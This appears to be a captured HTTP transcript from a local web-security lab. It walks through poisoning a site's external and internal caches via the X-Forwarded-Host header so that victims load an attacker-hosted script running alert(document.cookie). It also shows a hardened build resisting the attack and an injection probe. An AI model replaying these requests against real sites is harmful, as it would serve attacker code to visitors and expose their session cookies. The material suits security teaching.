@@ -1,0 +1,128 @@
+======================================================================
+ Lab: Internal cache poisoning - raw HTTP transcript
+ captured: 2026-11-18T14:39:16Z
+ vulnerable : http://127.0.0.1:6910   hardened : http://127.0.0.1:6911   attacker : 127.0.0.1:6912
+======================================================================
+
+----------------------------------------------------------------------
+[1] Baseline: the home page is a cache oracle (query string is keyed)
+----------------------------------------------------------------------
+>>> GET /?cb=e1
+HTTP/1.1 200 OK
+Content-Type: text/html; charset=utf-8
+X-Cache: miss
+Cache-Control: max-age=45
+Content-Length: 3518
+
+<!DOCTYPE html>
+<html>
+--- (repeat) ---
+>>> GET /?cb=e1
+HTTP/1.1 200 OK
+X-Cache: hit
+Cache-Control: max-age=45
+                        <h2>Introduction to HTTP/2</h2>
+                        <p>HTTP/2 introduced multiplexing...</p>
+
+----------------------------------------------------------------------
+[2] X-Forwarded-Host rewrites canonical + analytics.js immediately,
+    but geolocate.js is served from a SEPARATE internal cache
+----------------------------------------------------------------------
+>>> GET /?cb=e2   X-Forwarded-Host: 127.0.0.1:6912
+HTTP/1.1 200 OK
+X-Cache: miss
+        <link rel="canonical" href='//127.0.0.1:6912/'/>
+                        <h2>Introduction to HTTP/2</h2>
+                        <p>HTTP/2 introduced multiplexing...</p>
+            <script type="text/javascript" src="//127.0.0.1:6912/resources/js/analytics.js"></script>
+            <script src=//127.0.0.1:6910/js/geolocate.js?callback=loadCountry></script>
+
+----------------------------------------------------------------------
+[3] Replaying with a fresh cache buster eventually flips the internal
+    fragment (internal cache is NOT keyed on the query string, but its
+    own TTL has to lapse before it re-renders)
+----------------------------------------------------------------------
+  replay 1 -> geolocate.js host = 127.0.0.1:6910
+  replay 2 -> geolocate.js host = 127.0.0.1:6910
+  replay 3 -> geolocate.js host = 127.0.0.1:6910
+  replay 4 -> geolocate.js host = 127.0.0.1:6910
+  replay 5 -> geolocate.js host = 127.0.0.1:6910
+  replay 6 -> geolocate.js host = 127.0.0.1:6912
+  ** internal fragment is now poisoned **
+
+----------------------------------------------------------------------
+[4] PROOF the internal cache ignores the query string: a brand-new
+    query WITHOUT X-Forwarded-Host still loads the attacker's script
+    while canonical + analytics.js revert to the real host
+----------------------------------------------------------------------
+>>> GET /?cb=prove1   (no X-Forwarded-Host)
+HTTP/1.1 200 OK
+X-Cache: miss
+        <link rel="canonical" href='//127.0.0.1:6910/'/>
+                        <h2>Introduction to HTTP/2</h2>
+                        <p>HTTP/2 introduced multiplexing...</p>
+            <script type="text/javascript" src="//127.0.0.1:6910/resources/js/analytics.js"></script>
+            <script src=//127.0.0.1:6912/js/geolocate.js?callback=loadCountry></script>
+
+----------------------------------------------------------------------
+[5] Poison the EXTERNAL entry for / itself
+----------------------------------------------------------------------
+>>> GET /reset
+HTTP 200
+>>> GET /   X-Forwarded-Host: 127.0.0.1:6912
+HTTP/1.1 200 OK
+X-Cache: miss
+        <link rel="canonical" href='//127.0.0.1:6912/'/>
+                        <h2>Introduction to HTTP/2</h2>
+                        <p>HTTP/2 introduced multiplexing...</p>
+            <script type="text/javascript" src="//127.0.0.1:6912/resources/js/analytics.js"></script>
+            <script src=//127.0.0.1:6912/js/geolocate.js?callback=loadCountry></script>
+
+----------------------------------------------------------------------
+[6] Victim emulation: a plain GET / with NO headers gets the poisoned
+    page from cache and fetches the attacker's geolocate.js
+----------------------------------------------------------------------
+>>> GET /   (victim, no X-Forwarded-Host)
+HTTP/1.1 200 OK
+X-Cache: hit
+        <link rel="canonical" href='//127.0.0.1:6912/'/>
+                        <h2>Introduction to HTTP/2</h2>
+                        <p>HTTP/2 introduced multiplexing...</p>
+            <script type="text/javascript" src="//127.0.0.1:6912/resources/js/analytics.js"></script>
+            <script src=//127.0.0.1:6912/js/geolocate.js?callback=loadCountry></script>
+
+>>> GET /js/geolocate.js?callback=loadCountry   (on the attacker server)
+HTTP/1.1 200 OK
+Content-Type: application/javascript; charset=utf-8
+Access-Control-Allow-Origin: *
+Cache-Control: no-store
+Content-Length: 22
+
+--- body ---
+alert(document.cookie)
+  => the victim's browser executes alert(document.cookie)
+
+----------------------------------------------------------------------
+[7] Hardened build: X-Forwarded-Host is ignored, Vary is sent, and a
+    poisoned fragment cannot survive
+----------------------------------------------------------------------
+>>> GET /reset   (hardened)
+HTTP 200
+>>> GET /?cb=s1   X-Forwarded-Host: 127.0.0.1:6912   (hardened)
+HTTP/1.1 200 OK
+X-Cache: miss
+Vary: x-forwarded-host
+        <link rel="canonical" href='//127.0.0.1:6911/'/>
+                        <h2>Introduction to HTTP/2</h2>
+                        <p>HTTP/2 introduced multiplexing...</p>
+            <script type="text/javascript" src="//127.0.0.1:6911/resources/js/analytics.js"></script>
+            <script src=//<lab-host>/js/geolocate.js?callback=loadCountry></script>
+
+>>> GET /?cb=s2   X-Forwarded-Host: evil</script><img src=x>   (hardened)
+        <link rel="canonical" href='//127.0.0.1:6911/'/>
+            <script src=//<lab-host>/js/geolocate.js?callback=loadCountry></script>
+  (no attacker markup in the response)
+
+======================================================================
+RESULT: SOLVED
+======================================================================
